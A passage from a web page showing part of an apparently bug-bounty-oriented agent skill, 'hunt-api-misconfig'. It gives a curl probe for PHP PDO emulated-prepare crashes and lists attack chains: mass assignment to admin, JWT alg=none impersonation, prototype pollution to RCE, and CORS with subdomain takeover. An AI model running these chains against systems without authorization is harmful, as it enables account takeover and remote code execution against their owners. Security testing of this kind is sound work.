down)&quot;<br>```</li></ol><p>All 4 tests verify the core API misconfig probing capability.</p><hr><h4>Related Skills &amp; Chains</h4><h5>Phase X — PDO Emulated Prepares Risk</h5><p>PHP&#x27;s PDO driver mode <code>PDO::ATTR_EMULATE_PREPARES =&gt; true</code> forces client-side query rewriting instead of native DBMS prepared statements. While sometimes required (PgBouncer compatibility, legacy DB drivers), this mode:</p><ol><li>Passes untrusted input through C-level string functions (<code>strncat</code>, <code>strcpy</code>) that truncate on NUL bytes</li><li>Relies on driver-side escaping (not server-side parameter binding) — single quoting bug = SQLi</li><li>Can crash the PHP process on malformed multibyte input (NULL pointer deref, CVE-2025-14180)</li></ol><pre><code class="language-bash"># Detect emulated prepares: force an invalid multibyte sequence
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/checkout&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;product_id&quot;:101,&quot;notes&quot;:&quot;alice\x99&quot;}&#x27;
+# If server returns 502/connection-reset instead of 400 → likely emulated prepares crash</code></pre><p>When emulated prepares are active, treat ALL user input as potentially binary-unsafe. Even <code>PDO::quote()</code> + <code>PDO::prepare()</code> is not safe on drivers with <code>strncat()</code> internals.</p><ul><li><strong><code>hunt-ato</code></strong> — Mass assignment on signup/profile is the fastest path to admin. Chain primitive: API mass assignment + <code>hunt-ato</code> → <code>role=admin</code> set on signup → ATO via privileged role on first login.</li><li><strong><code>hunt-auth-bypass</code></strong> — JWT flaws collapse the entire auth layer. Chain primitive: JWT <code>alg=none</code> + <code>hunt-auth-bypass</code> → impersonate any user by setting <code>sub</code> to victim ID, no signature required.</li><li><strong><code>hunt-rce</code></strong> — Prototype pollution gadgets in Node.js dependencies (lodash, mongoose, jQuery) reach <code>child_process.spawn</code>. Chain primitive: Prototype pollution (<code>__proto__.shell=true</code>) + <code>hunt-rce</code> (Node.js gadget chain) → RCE on the API node.</li><li><strong><code>hunt-subdomain</code></strong> — CORS regex with wildcard subdomain trusts a takeoverable host. Chain primitive: CORS allowlist <code>*.target.com</code> + subdomain takeover → attacker-controlled origin reads credentialed API responses.</li><li><strong><code>security-arsenal</code></strong> — Load the JWT Attack Payloads section (alg=none, kid path traversal, JWK injection, embedded JWK) and the Mass-Assignment Field Wordlist (<code>is_admin</code>, <code>role</code>, <code>verified</code>, <code>permissions</code>, <code>org_id</code>, <code>tenant_id</code>).</li><li><strong><code>triage-validation</code></strong> — Apply the Server-Policy-vs-State gate: a permissive CORS header alone is informational; demonstrate actual cross-origin credentialed read of sensitive data before reporting.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-api-misconfig">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-api-misconfig</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 f3a50fc7f957de1dc89bdc603fee4ba38ffd7412a7434227cec2ae1ebcc6751f</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
